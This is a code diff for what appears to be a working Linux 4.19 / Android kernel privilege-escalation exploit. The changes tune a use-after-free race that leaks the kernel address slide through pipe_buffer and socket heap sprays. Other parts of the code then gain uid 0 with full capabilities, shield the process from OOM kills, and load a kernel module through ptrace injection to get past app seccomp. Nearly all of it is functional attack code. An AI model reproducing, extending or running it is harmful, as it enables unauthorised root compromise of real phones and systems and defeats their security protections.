@@ -968,22 +968,23 @@ static void *leak_aux_thread(void *o) {
 }
 
 static int make_leak_aux_pair(const struct sock_filter *prog, int nins, int *tx_out, int *rx_out) {
-    struct sockaddr_in6 a;
+    /* Match the verified 4.19 UAR reference: IPv4 loopback listener with the
+     * classic BPF filter attached to the accepted socket. */
+    struct sockaddr_in a;
     memset(&a, 0, sizeof(a));
-    a.sin6_family = AF_INET6;
-    a.sin6_addr = in6addr_any;
-    a.sin6_port = 0;
+    a.sin_family = AF_INET;
+    a.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    a.sin_port = 0;
     socklen_t al = sizeof(a);
-    int l = socket(AF_INET6, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    int l = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (l < 0) return -1;
     set_opt(l, SOL_SOCKET, SO_REUSEADDR, 1);
-    if (bind(l, (struct sockaddr *)&a, sizeof(a)) || listen(l, 16) ||
+    set_opt(l, IPPROTO_TCP, TCP_NODELAY, 1);
+    if (bind(l, (struct sockaddr *)&a, sizeof(a)) || listen(l, 64) ||
         getsockname(l, (struct sockaddr *)&a, &al)) { close(l); return -1; }
-    a.sin6_addr = in6addr_loopback;
-    int tx = socket(AF_INET6, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+    int tx = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
     if (tx < 0) { close(l); return -1; }
     set_opt(tx, IPPROTO_TCP, TCP_NODELAY, 1);
-    set_opt(tx, IPPROTO_TCP, TCP_USER_TIMEOUT, 65000);
     if (connect_until(tx, (struct sockaddr *)&a, sizeof(a), deadline_ms(1000))) {
         close(tx); close(l); return -1;
     }
@@ -1007,8 +1008,13 @@ static int make_leak_aux_pair(const struct sock_filter *prog, int nins, int *tx_
     return 0;
 }
 
-/* one leak attempt: mirrors one_write_attempt's guard/race tuning, and on a
- * root gate runs the UAR leak sequence instead of the fake-skb purge. */
+/* One UAR KASLR leak attempt. Follows the verified 4.19 reference
+ * (muling0721/cve-2026-143204-kernel4.19): the read primitive needs no
+ * PCLM50 guard pairs, uses an IPv4 loopback aux pair, and after a valid scan
+ * retires+closes the 384 pipe rings so they do not pin 48 MiB of pipe pages
+ * and kmalloc-2k rings while the subsequent root_gate writes run from this
+ * same process. Only genuinely hazardous sockets (aux pair, victim, old)
+ * stay open through keep_fd(). */
 static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t *slide_out) {
     const int cpu_tuples[8][4] = {
         {0, 1, 2, 3}, {1, 2, 3, 0}, {2, 3, 0, 1}, {3, 0, 1, 2},
@@ -1028,37 +1034,12 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
         park_forever("keep fd limit");
     }
 
-    int pairs_made = 0;
-    memset(g_guards, -1, sizeof(g_guards));
-    g_guard_listener = -1;
-    pin_cpu(q_cpu);
-    if (guard_establish_all(FULL_GUARD_COUNT, &pairs_made) != 0 || pairs_made < (int)FULL_PRE_GUARD_COUNT) {
-        logmsg("[leak] guard establish failed made=%d", pairs_made);
-        cleanup_guards_abortive(pairs_made);
-        drain_spray_sockets();
-        return 0;
-    }
-    int pre_ok = (arm_guards_range(0, FULL_FIRST_DRAIN_COUNT) == 0);
-    int rc[4] = { q_cpu, v_cpu, morph_cpu, old_cpu };
-    for (unsigned i = 0; i < 4 && pre_ok; i++) {
-        unsigned fg = FULL_PRE_GUARD_COUNT - (i + 1U) * FULL_RECLAIM_GUARDS_PER_CPU;
-        unsigned eg = fg + FULL_RECLAIM_GUARDS_PER_CPU;
-        pin_cpu(rc[i]);
-        if (arm_guards_range(fg, eg) != 0) pre_ok = 0;
-    }
     pin_cpu(q_cpu);
 
-    /* auxiliary pair: L is dropped by the slow filter, B goes OOO */
+    /* auxiliary pair: L is delayed by the slow filter, B goes OOO */
     int aux_tx = -1, aux_rx = -1;
     if (make_leak_aux_pair(prog, nins, &aux_tx, &aux_rx) != 0) {
         logmsg("[leak] aux pair failed errno=%d", errno);
-        if (pre_ok) {
-            pin_cpu(q_cpu);
-            drain_guards_range(0, FULL_FIRST_DRAIN_COUNT, 0);
-            reclaim_reserved_guards(rc);
-        }
-        cleanup_guards_abortive(pairs_made);
-        drain_spray_sockets();
         return 0;
     }
     struct leak_aux_arg aux;
@@ -1068,8 +1049,6 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
     if (pthread_create(&aux_th, NULL, leak_aux_thread, &aux) != 0) {
         logmsg("[leak] aux thread failed");
         close(aux_tx); close(aux_rx);
-        cleanup_guards_abortive(pairs_made);
-        drain_spray_sockets();
         return 0;
     }
     uint64_t dl = deadline_ms(1500);
@@ -1077,19 +1056,12 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
     int aux_err = atomic_load(&aux.error);
     int queued = -1;
     ioctl(aux_rx, FIONREAD, &queued);
-    if (!atomic_load(&aux.ready) || aux_err) {
-        logmsg("[leak] aux L failed ready=%d err=%d", atomic_load(&aux.ready), aux_err);
+    if (!atomic_load(&aux.ready) || aux_err || queued != 0) {
+        logmsg("[leak] aux L failed ready=%d err=%d queued=%d", atomic_load(&aux.ready), aux_err, queued);
         atomic_store(&aux.phase, -1);
         atomic_store(&aux.release, 1);
         pthread_join(aux_th, NULL);
         close(aux_tx); close(aux_rx);
-        if (pre_ok) {
-            pin_cpu(q_cpu);
-            drain_guards_range(0, FULL_FIRST_DRAIN_COUNT, 0);
-            reclaim_reserved_guards(rc);
-        }
-        cleanup_guards_abortive(pairs_made);
-        drain_spray_sockets();
         return 0;
     }
 
@@ -1105,13 +1077,6 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
         pthread_join(aux_th, NULL);
         close(aux_tx); close(aux_rx);
         keep_fd(rr.victim_fd); keep_fd(rr.q_fd); keep_fd(rr.old_fd);
-        if (pre_ok) {
-            pin_cpu(q_cpu);
-            drain_guards_range(0, FULL_FIRST_DRAIN_COUNT, 0);
-            reclaim_reserved_guards(rc);
-        }
-        cleanup_guards_abortive(pairs_made);
-        drain_spray_sockets();
         logmsg("[%s] leak miss seq=%llu preG=%d oob=%d rmb=%u rma=%u conn=%d dly=%u nu=%d",
                tag, seq, rr.pre_gate, rr.oob_before, rr.rmb, rr.rma, rr.connected, delay_us, n_units);
         return 0;
@@ -1158,7 +1123,7 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
         if (queued >= LEAK_LOST_SIZE + LEAK_B_SIZE) break;
         usleep(1000);
     }
-    int mr = set_opt(aux_rx, IPPROTO_IPV6, IPV6_MINHOPCOUNT, 200);
+    int mr = set_opt(aux_rx, IPPROTO_IP, IP_MINTTL, 200);
     int consumed = 0;
     unsigned char cb[LEAK_LOST_SIZE];
     dl = deadline_ms(1000);
@@ -1211,27 +1176,30 @@ static int one_leak_attempt(struct sock_filter *prog, const char *tag, uint64_t 
            tag, got, (unsigned long long)words[0], (unsigned long long)words[1],
            (unsigned long long)words[2], (unsigned long long)cand, (unsigned long long)slide, ok,
            dr, mr, queued, consumed, unacked, resized, filled);
+
+    /* Pipe rings are not hazardous after the candidate has been read: the
+     * 4.19 reference retires them to 16 KiB and closes both ends. This frees
+     * ~48 MiB and 768 fds before the first root_gate write. */
+    int retired = 0, closed_pipes = 0;
+    if (pipes) {
+        for (int i = 0; i < made; i++) {
+            if (fcntl(pipes[i][1], F_SETPIPE_SZ, LEAK_PIPE_RETIRE_SIZE) == LEAK_PIPE_RETIRE_SIZE) retired++;
+            if (close(pipes[i][0]) == 0) closed_pipes++;
+            if (close(pipes[i][1]) == 0) closed_pipes++;
+        }
+        free(pipes);
+    }
+    logmsg("[%s] leak pipes retired=%d/%d closed=%d/%d", tag, retired, made, closed_pipes, made * 2);
+
+    keep_fd(aux_tx); keep_fd(aux_rx);
+    keep_fd(rr.victim_fd);
+    if (rr.old_fd >= 0) keep_fd(rr.old_fd);
     if (ok) {
         *slide_out = slide;
-        for (int i = 0; i < made; i++) { keep_fd(pipes[i][0]); keep_fd(pipes[i][1]); }
-        keep_fd(aux_tx); keep_fd(aux_rx);
-        keep_fd(rr.victim_fd);
-        if (rr.old_fd >= 0) keep_fd(rr.old_fd);
         logmsg("[%s] LEAK OK slide=%#llx text=%#llx", tag, (unsigned long long)slide,
                (unsigned long long)(KTEXT_LINK_VA + slide));
         return 2;
     }
-    if (pipes) {
-        for (int i = 0; i < made; i++) {
-            fcntl(pipes[i][1], F_SETPIPE_SZ, LEAK_PIPE_RETIRE_SIZE);
-            close(pipes[i][0]);
-            close(pipes[i][1]);
-        }
-        free(pipes);
-    }
-    keep_fd(aux_tx); keep_fd(aux_rx);
-    keep_fd(rr.victim_fd);
-    if (rr.old_fd >= 0) keep_fd(rr.old_fd);
     logmsg("[%s] LEAK FAIL candidate rejected; retrying", tag);
     return 0;
 }
@@ -2329,8 +2297,7 @@ int main(int argc, char **argv) {
     struct sock_filter *prog = calloc(4096, sizeof(*prog));
     if (g_app_mode) {
         /* app uid cannot perf_event_open under SELinux Enforcing: use the
-         * pipe_buffer leak through the same UAF race. */
-        prep_spray_sockets();
+         * UAR pipe_buffer leak. */
         g_slide = leak_slide_uar(prog, max_att > 0 ? max_att : 30);
     } else {
         g_slide = leak_slide();
@@ -2346,7 +2313,7 @@ int main(int argc, char **argv) {
         return 0;
     }
 
-    if (!g_app_mode) prep_spray_sockets();
+    prep_spray_sockets();
 
     if (!strcmp(mode, "perm")) {
         char mb[160];
@@ -2551,6 +2518,12 @@ int main(int argc, char **argv) {
         write_marker("cph_uid", "ok\n");
         logmsg("[cph] CapEff=%#llx CapPrm=%#llx CapBnd=%#llx", read_status_cap("CapEff"),
                read_status_cap("CapPrm"), read_status_cap("CapBnd"));
+        if (g_app_mode) {
+            /* uid 0 + full caps + permissive: leave the app's phantom cgroup
+             * and lower oom_score_adj before the remaining work so the
+             * parked hazardous fds cannot be torn down by a process trim. */
+            harden_park_process("app-uid0");
+        }
 
         /* 6) install ksud + relocated 4.19 LKM and load it (ptrace injection in
          *    app mode because app seccomp kills finit_module). */
